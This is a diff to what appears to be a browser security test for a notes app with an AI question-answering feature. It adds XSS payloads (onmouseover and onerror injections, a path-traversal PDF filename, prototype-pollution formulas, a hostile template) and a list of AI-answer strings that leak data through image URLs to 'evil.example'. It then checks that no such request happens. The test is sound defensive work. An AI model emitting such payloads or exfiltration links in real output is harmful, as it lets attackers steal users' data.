@@ -79,24 +79,28 @@ const database = {
       { id: ids.u, name: 'Link', type: 'url' },
       { id: ids.s, name: 'Pick', type: 'select', options: [{ id: 'o', name: IMG, color: `red" onmouseover="${JS}` }] },
       { id: ids.f, name: 'Formula', type: 'formula', formula: `"${JS}"` },
+      { id: 'dt', name: IMG, type: 'date' },
       { id: 'g', name: 'Formula 2', type: 'formula', formula: 'constructor.constructor("window.__xss=1")()' },
       { id: 'h', name: 'Formula 3', type: 'formula', formula: '__proto__("x")' },
     ],
-    rows: URLS.map((u, i) => ({ id: `r${i}`, cells: { n: HTML[i % HTML.length], u, s: 'o' } })),
+    rows: URLS.map((u, i) => ({ id: `r${i}`, cells: { n: HTML[i % HTML.length], u, s: 'o', dt: i % 2 ? new Date().toISOString().slice(0, 10) : IMG } })),
     views: [
       { id: 'v', name: 'Chart', type: 'chart', filters: [], chart: { kind: 'bar', x: 's', agg: 'count' } },
       { id: 'w', name: IMG, type: 'table', filters: [] },
+      { id: 'b', name: IMG, type: 'board', filters: [], groupBy: 's' },
+      { id: 'c', name: IMG, type: 'calendar', filters: [], dateBy: 'dt' },
     ],
   },
 }
-const table = { ...database, attrs: { ...database.attrs, id: 'e', views: [database.attrs.views[1]] } }
+const only = (view) => ({ ...database, attrs: { ...database.attrs, id: `only${view}`, views: [database.attrs.views[view]] } })
+const table = only(1)
 
 const NOTES = {
   'Links': [...URLS.map((href) => p(text('click me', { type: 'link', attrs: { href } }))), p(text('fine', { type: 'link', attrs: { href: 'https://example.com/' } }))],
   'Images': [...URLS, '/api/notes', '//evil.example/x.png'].map((src) => ({ type: 'image', attrs: { src, alt: IMG, title: IMG, occlusions: [{ x: `1;background:url(${src})`, y: IMG, w: {}, h: null }] } })),
   'Formulas': FORMULAS.flatMap((latex) => [{ type: 'blockMath', attrs: { latex } }, p({ type: 'inlineMath', attrs: { latex } })]),
   'Diagrams': DIAGRAMS.map((code) => ({ type: 'mermaid', attrs: { code } })),
-  'Databases': [database, table],
+  'Databases': [database, table, only(2), only(3)],
   'Blocks': [
     { type: 'callout', attrs: { kind: 'constructor' }, content: [p(text(IMG))] },
     { type: 'pageLink', attrs: { noteId: 99999, title: IMG } },
@@ -119,6 +123,21 @@ const MARKDOWN = [
   `> [!${IMG}] ${IMG}\n> ${IMG}`,
   `| ${IMG} |\n|---|\n| [x](javascript:${JS}) |`,
 ].join('\n\n')
+
+// saved conversations of the page Ask; "x.pdf" is a real file with a hostile name for its page
+const passage = (more) => ({ kind: 'note', title: IMG, heading: IMG, folder: IMG, anchor: IMG, text: HTML.join(' '), ...more })
+const CONVERSATION = {
+  title: `Saved ${IMG}`,
+  scope: null,
+  messages: [
+    { role: 'user', content: MARKDOWN },
+    { role: 'assistant', ai: true, content: `First [1] second [2] ${MARKDOWN}`, passages: [passage({ kind: 'pdf', pdf: 'hostile.pdf', page: 1 }), passage({ note_id: 1 }), passage({ kind: 'pdf', pdf: `../../x"><img src=x onerror=${JS}>.pdf`, page: 1 })] },
+    { role: 'user', content: IMG },
+    { role: 'assistant', content: '', passages: [passage({ note_id: 1 })] },
+  ],
+}
+// an answer that tries to get text out through the address of a picture, once it is saved as a note
+const LEAKS = ['![x](http://evil.example/leak.png?secret)', '![x][r]\n\n[r]: http://evil.example/leak.png?ref', '<img src="http://evil.example/leak.png?html">', '```mermaid\nflowchart LR\n A@{ img: "http://evil.example/leak.png?diagram", w: 9, h: 9 }\n```', '$\\includegraphics{http://evil.example/leak.png?math}$']
 
 // ---- harmless content that must keep working -------------------------------------------
 
@@ -190,7 +209,7 @@ const outside = createServer((req, res) => {
   if (req.url.endsWith('/chat/completions')) {
     res.writeHead(200, { 'Content-Type': 'text/event-stream' })
     for (const odd of ['5', '[]', '{"choices":[5]}', '{"choices":[{"delta":{"content":7}}]}', '{"error":null}']) if (odd !== '{"error":null}') res.write(`data: ${odd}\n\n`)
-    for (const part of [MARKDOWN, `\n\n$${FORMULAS[0]}$`]) res.write(`data: ${JSON.stringify({ choices: [{ delta: { content: part } }] })}\n\n`)
+    for (const part of ['The needle [1]. ', MARKDOWN, `\n\n$${FORMULAS[0]}$\n\n`, LEAKS.join('\n\n')]) res.write(`data: ${JSON.stringify({ choices: [{ delta: { content: part } }] })}\n\n`)
     return res.end('data: [DONE]\n\n')
   }
   res.writeHead(404).end()
@@ -201,7 +220,12 @@ const svg = `<svg xmlns="http://www.w3.org/2000/svg" width="20" height="20"><scr
 writeFileSync(join(dir, 'vault/attachments/a.svg'), svg)
 writeFileSync(join(dir, 'vault/attachments/a.html'), `<script>${JS};fetch('/api/notes',{method:'POST',body:'{"title":"written by html"}'})</script>`)
 writeFileSync(join(dir, 'vault/attachments/a.js'), JS)
+writeFileSync(join(dir, 'vault/attachments/hostile.pdf'), pdf(HTML.join(' ').replace(/[()\\]/g, '\\$&')))
 writeFileSync(join(dir, 'vault/From disk.md'), MARKDOWN)
+mkdirSync(join(dir, 'vault/.trash'))
+writeFileSync(join(dir, 'vault/.trash/Thrown away.md'), MARKDOWN)
+mkdirSync(join(dir, 'vault/Templates'))
+writeFileSync(join(dir, 'vault/Templates/Hostile template.md'), `{{title}} {{date:[<img src=x onerror=${JS}>]}} ${JS}\n\n${MARKDOWN}`)
 const server = spawn(bin, [], {
   env: { ...process.env, PORT: String(port), SYNAPSE_LAN_PORT: String(port + 1), SYNAPSE_STATIC: join(root, 'frontend/dist'), SYNAPSE_VAULT: join(dir, 'vault'), SYNAPSE_CONFIG_DIR: join(dir, 'config'), SYNAPSE_MODEL: '', SYNAPSE_PASSWORD: '' },
   stdio: ['ignore', 'ignore', 'inherit'],
@@ -223,6 +247,9 @@ try {
   await call('/notes', 'POST', { title: `Needle ${IMG}`, content: { type: 'doc', content: [p(text('in the tree'))] } })
   await call('/notes', 'POST', { title: 'Raw', markdown: MARKDOWN })
   await call('/notes', 'POST', { title: 'Harmless', content: { type: 'doc', content: GOOD } })
+  await call('/ask/chats', 'POST', CONVERSATION)
+  const old = await call('/notes', 'POST', { title: 'Older', markdown: MARKDOWN })
+  await call(`/notes/${old.id}`, 'PUT', { title: 'Older', markdown: 'now empty' })
   await call('/settings', 'PUT', { ai: { provider: 'custom', base_url: `http://127.0.0.1:${port + 2}/v1`, model: 'x' } })
 
   browser = await playwright.chromium.launch({ channel: process.env.CHANNEL || undefined })
@@ -292,6 +319,69 @@ try {
   await page.waitForSelector('.snippet')
   await inspect('search results')
   await search.fill('')
+
+  await page.keyboard.press('Control+k')
+  await page.locator('.palette input').fill('needle')
+  await page.waitForSelector('.palette-snippet')
+  await inspect('quick switcher')
+  await page.keyboard.press('Escape')
+
+  // earlier versions and the trash
+  await open('Older')
+  await page.locator('.note-top button[title="History"]').click()
+  await page.locator('.hist [role=tab]').first().waitFor()
+  await page.waitForTimeout(500)
+  await inspect('differences to an earlier version')
+  await page.locator('.hist [role=tab]').last().click()
+  await page.waitForSelector('.hist .ProseMirror')
+  await page.waitForTimeout(1500)
+  check((await page.locator('.hist .ProseMirror a, .hist .ProseMirror img').count()) > 0, 'the preview shows the earlier version')
+  await inspect('preview of an earlier version')
+  await page.keyboard.press('Escape')
+  await page.locator('button[title="Trash"]').click()
+  await page.locator('.trash-name', { hasText: 'Thrown away' }).click()
+  await page.waitForSelector('.modal .ProseMirror')
+  await page.waitForTimeout(1500)
+  await inspect('preview in the trash')
+  await page.keyboard.press('Escape')
+
+  // templates
+  const { id: blank } = await call('/notes', 'POST', { title: `Blank ${IMG}`, content: { type: 'doc', content: [p()] } })
+  await page.goto(base)
+  await page.locator('.tree-row', { hasText: 'Blank' }).click()
+  await page.locator('.template-chips button', { hasText: 'Hostile template' }).click()
+  await page.waitForTimeout(1500)
+  check((await page.locator('.ProseMirror').innerText()).includes('Blank <img'), 'the template is filled in')
+  await inspect('note from a template')
+  await call(`/notes/${blank}`, 'DELETE', {}).catch(() => {})
+
+  // questions to notes and PDFs
+  await page.goto(base)
+  await page.locator('.nav-item', { hasText: 'Ask' }).click()
+  await page.locator('.ask-top button').first().click()
+  await inspect('list of conversations')
+  await page.locator('.ask-history-open').click()
+  await page.waitForSelector('.ask-answer .md')
+  await inspect('saved conversation')
+  await page.locator('.ask-answer .cite').first().click()
+  await page.waitForSelector('.pdf-viewer canvas')
+  await page.waitForFunction(() => document.querySelector('.pdf-page canvas')?.width > 300 && !document.querySelector('.pdf-page .muted'), null, { timeout: 8000 }).catch(() => {})
+  await page.waitForTimeout(500)
+  check(await page.locator('.pdf-page canvas').evaluate((c) => c.getContext('2d').getImageData(0, 0, c.width, c.height).data.some((v, i) => i % 4 === 0 && v < 100)), 'the PDF viewer draws the page')
+  await inspect('PDF viewer')
+  await page.keyboard.press('Escape')
+  await page.locator('.ask-top button').nth(1).click()
+  await page.locator('.ask-composer textarea').fill('needle')
+  await page.keyboard.press('Enter')
+  await page.waitForSelector('.ask-answer .ask-actions')
+  await inspect('answer with sources')
+  const before = requests.length
+  await page.locator('.ask-answer button, .ask-actions button', { hasText: 'Save as note' }).first().click()
+  await page.locator('.ask-actions button', { hasText: 'Saved' }).click()
+  await page.waitForSelector('.ProseMirror')
+  await page.waitForTimeout(1500)
+  await inspect('answer saved as a note')
+  check(!requests.slice(before).some((u) => u.includes('evil.example')), 'a saved answer asks no other website for anything')
 
   // AI chat
   await open('Links')
